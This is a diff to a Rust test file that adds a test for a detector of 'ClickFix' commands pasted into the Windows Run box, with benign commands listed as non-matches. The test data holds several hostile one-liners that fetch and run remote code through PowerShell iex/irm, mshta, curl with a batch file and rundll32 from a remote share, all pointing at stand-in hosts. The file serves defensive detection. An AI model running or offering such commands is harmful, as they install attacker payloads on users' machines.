@@ -1526,3 +1526,15 @@ fn dropper_locations_list_programs_three_folders_deep() {
     got.sort();
     assert_eq!(got, [r"a\b\z.dll", r"a\y.ps1", r"x.exe"]);
 }
+
+#[test]
+fn clickfix_commands_from_the_run_box() {
+    for bad in [r#"powershell -w h -c "iex(irm https://check-captcha.example/v)""#, "mshta https://x.example/verify.hta",
+                r#"cmd /c curl -s http://x.example/a.bat -o %temp%\a.bat & %temp%\a.bat"#, "powershell -enc SQBFAFgA",
+                r"rundll32 \\203.0.113.5\share\v.dll,Start"] {
+        assert!(sys::clickfix(bad), "{bad}");
+    }
+    for ok in ["powershell", "cmd", "notepad", "https://example.com", "control", r"\nas\photos", "msconfig", "regedit"] {
+        assert!(!sys::clickfix(ok), "{ok}");
+    }
+}
